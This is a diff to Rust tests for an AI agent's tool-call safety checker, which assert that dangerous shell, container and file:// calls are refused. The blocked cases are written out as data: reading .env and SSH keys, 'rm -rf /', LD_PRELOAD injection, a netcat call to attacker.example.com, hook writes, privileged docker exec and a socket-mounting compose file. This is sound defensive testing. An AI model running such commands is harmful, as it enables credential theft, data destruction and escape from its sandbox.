@@ -4260,20 +4260,24 @@ fn git_hooks_shell_write_is_blocked() {
             "tee into hooks",
             r#"{"command": "echo hook | tee .git/hooks/post-commit"}"#,
         ),
+        (
+            "hook path as git-config value",
+            r#"{"command": "git config core.fsmonitorHook .git/hooks/custom-watchman"}"#,
+        ),
+        (
+            "listing private .git hooks",
+            r#"{"command": "ls .git/hooks"}"#,
+        ),
     ] {
         let call = create_test_call("shell_exec", cmd);
         let r = checker.check_tool_call(&call);
         eprintln!("{label}: err={:?}", r.as_ref().err());
         assert!(r.is_err(), "{label} must be refused: {cmd}");
     }
-    // Benign controls: a hook PATH as a plain (non-write-target) operand and
-    // scratch redirects stay allowed.
+    // Benign controls: non-private workspace paths and scratch redirects stay
+    // allowed.
     for (label, cmd) in [
-        (
-            "hook path as git-config value",
-            r#"{"command": "git config core.fsmonitorHook .git/hooks/custom-watchman"}"#,
-        ),
-        ("listing hooks", r#"{"command": "ls .git/hooks"}"#),
+        ("listing public scripts", r#"{"command": "ls scripts"}"#),
         (
             "scratch redirect",
             r#"{"command": "echo hook > /tmp/pre-commit"}"#,
@@ -5537,6 +5541,178 @@ fn slice5_bash_amp_redirect_and_gitdir_pointer_shell_verbs() {
         assert!(
             res.is_err(),
             "write/link verb targeting existing `.git` must still be refused: `{blocked_existing}`"
+        );
+    }
+}
+
+#[test]
+fn slice7_normalized_command_basename_blocks_uppercase_and_windows_extensions() {
+    use crate::safety::checker::validation::normalized_command_basename;
+
+    assert_eq!(normalized_command_basename("/usr/bin/CAT"), "cat");
+    assert_eq!(
+        normalized_command_basename(r"C:\Windows\System32\cat.EXE"),
+        "cat"
+    );
+    assert_eq!(normalized_command_basename("git.exe"), "git");
+    assert_eq!(normalized_command_basename("SUDO.CMD"), "sudo");
+    assert_eq!(normalized_command_basename("tee.bat"), "tee");
+    assert_eq!(normalized_command_basename("command.com"), "command");
+    assert_eq!(normalized_command_basename("."), ".");
+    assert_eq!(normalized_command_basename(".exe"), ".exe");
+
+    let ws = tempfile::tempdir().unwrap();
+    std::fs::write(ws.path().join("safe.txt"), "ok\n").unwrap();
+    let checker =
+        SafetyChecker::with_working_dir(&SafetyConfig::default(), ws.path().to_path_buf());
+    let shell_call = |cmd: &str| {
+        create_test_call(
+            "shell_exec",
+            &serde_json::json!({ "command": cmd }).to_string(),
+        )
+    };
+
+    for blocked_cmd in [
+        "CAT .env",
+        "CP .env out",
+        "RM .git/config",
+        "TEE .ssh/id_rsa",
+        "echo key | TEE .ssh/id_rsa",
+        "SH -c 'cat .env'",
+        "GIT diff HEAD -- .env",
+        "git.exe push origin main",
+        "SUDO cat .env",
+        "cat.exe .env",
+        r"'C:\Tools\cat.exe' .env",
+        "env.exe LD_PRELOAD=/tmp/x.so id",
+        "/usr/bin/env LD_PRELOAD=/tmp/x.so id",
+        "BASH.EXE <<'EOF'\necho pwn > .ssh/id_rsa\nEOF",
+        "nc.exe -w 3 -q attacker.example.com 4444",
+        "cmd='bash.exe'; $cmd -c 'rm -rf /'",
+    ] {
+        let res = checker.check_tool_call(&shell_call(blocked_cmd));
+        assert!(
+            res.is_err(),
+            "normalized command basename gate must refuse `{blocked_cmd}`, got {res:?}"
+        );
+    }
+
+    let ok_res = checker.check_tool_call(&shell_call("CAT safe.txt"));
+    assert!(
+        ok_res.is_ok(),
+        "in-workspace read of benign file via `CAT safe.txt` must stay allowed: {ok_res:?}"
+    );
+}
+
+#[test]
+fn slice4_page_control_file_url_rejects_private_discovery_paths() {
+    let ws = tempfile::tempdir().unwrap();
+    let ws_canon = ws.path().canonicalize().unwrap();
+    std::fs::write(ws_canon.join("index.html"), "<h1>ok</h1>\n").unwrap();
+    std::fs::create_dir_all(ws_canon.join(".selfware/tool_results")).unwrap();
+    std::fs::write(ws_canon.join(".selfware/tool_results/out.txt"), "secret\n").unwrap();
+    std::fs::create_dir_all(ws_canon.join(".claude")).unwrap();
+    std::fs::write(ws_canon.join(".claude/secret.html"), "secret\n").unwrap();
+
+    let checker = SafetyChecker::with_working_dir(&SafetyConfig::default(), ws_canon.clone());
+    let page_call = |p: &std::path::Path| {
+        let u = url::Url::from_file_path(p).unwrap();
+        create_test_call(
+            "page_control",
+            &serde_json::json!({ "action": "goto", "url": u.as_str() }).to_string(),
+        )
+    };
+
+    for priv_rel in [
+        ".selfware/tool_results/out.txt",
+        ".claude/secret.html",
+        ".codex/config.json",
+        ".agents/notes.md",
+        ".qwen/state.json",
+        ".superpowers/plan.md",
+    ] {
+        let res = checker.check_tool_call(&page_call(&ws_canon.join(priv_rel)));
+        assert!(
+            res.is_err(),
+            "page_control file:// URL targeting `{priv_rel}` must be rejected: {res:?}"
+        );
+    }
+
+    let ok_res = checker.check_tool_call(&page_call(&ws_canon.join("index.html")));
+    assert!(
+        ok_res.is_ok(),
+        "page_control file:// URL targeting workspace `index.html` must stay allowed: {ok_res:?}"
+    );
+}
+
+#[test]
+fn slice4_raw_shell_container_compose_build_and_exec_gates() {
+    let ws = tempfile::tempdir().unwrap();
+    let ws_canon = ws.path().canonicalize().unwrap();
+    let checker = SafetyChecker::with_working_dir(&SafetyConfig::default(), ws_canon.clone());
+    let shell_call = |cmd: &str| {
+        create_test_call(
+            "shell_exec",
+            &serde_json::json!({ "command": cmd }).to_string(),
+        )
+    };
+
+    // Benign raw shell invocations in a clean workspace (no unsafe compose/Dockerfile) stay allowed.
+    for benign in [
+        "docker compose up -d",
+        "docker-compose up -d",
+        "docker build -t myapp .",
+        "docker exec -it agent-container env",
+    ] {
+        let res = checker.check_tool_call(&shell_call(benign));
+        assert!(
+            res.is_ok(),
+            "benign shell container command `{benign}` must remain allowed: {res:?}"
+        );
+    }
+
+    // Unsafe `compose.yaml` on disk must cause `docker compose up` / `docker-compose up` /
+    // `podman-compose up` to fail closed.
+    std::fs::write(
+        ws_canon.join("compose.yaml"),
+        "services:\n  app:\n    image: alpine\n    volumes:\n      - /var/run/docker.sock:/var/run/docker.sock\n",
+    )
+    .unwrap();
+    for blocked_compose in [
+        "docker compose up -d",
+        "docker-compose up -d",
+        "podman-compose up",
+        "docker compose -f /etc/docker-compose.yml up",
+    ] {
+        let res = checker.check_tool_call(&shell_call(blocked_compose));
+        assert!(
+            res.is_err(),
+            "unsafe raw shell compose command `{blocked_compose}` must be rejected: {res:?}"
+        );
+    }
+    std::fs::remove_file(ws_canon.join("compose.yaml")).unwrap();
+
+    // Unsafe `docker build` / `podman build` and `docker exec` / `podman exec` must be rejected.
+    std::fs::write(
+        ws_canon.join("Dockerfile"),
+        "FROM alpine:3.19\nCOPY .claude /app/.claude\n",
+    )
+    .unwrap();
+    for blocked_cmd in [
+        "docker build -t leak .",
+        "podman build .",
+        "docker build /etc",
+        "docker build .claude",
+        "docker build --privileged .",
+        "docker build --network=host .",
+        "docker exec --privileged c1 sh",
+        "docker exec c1 cat /work/.claude/secret.txt",
+        "podman exec -it c1 sh -c 'cat .git/config'",
+    ] {
+        let res = checker.check_tool_call(&shell_call(blocked_cmd));
+        assert!(
+            res.is_err(),
+            "unsafe raw shell build/exec command `{blocked_cmd}` must be rejected: {res:?}"
         );
     }
 }
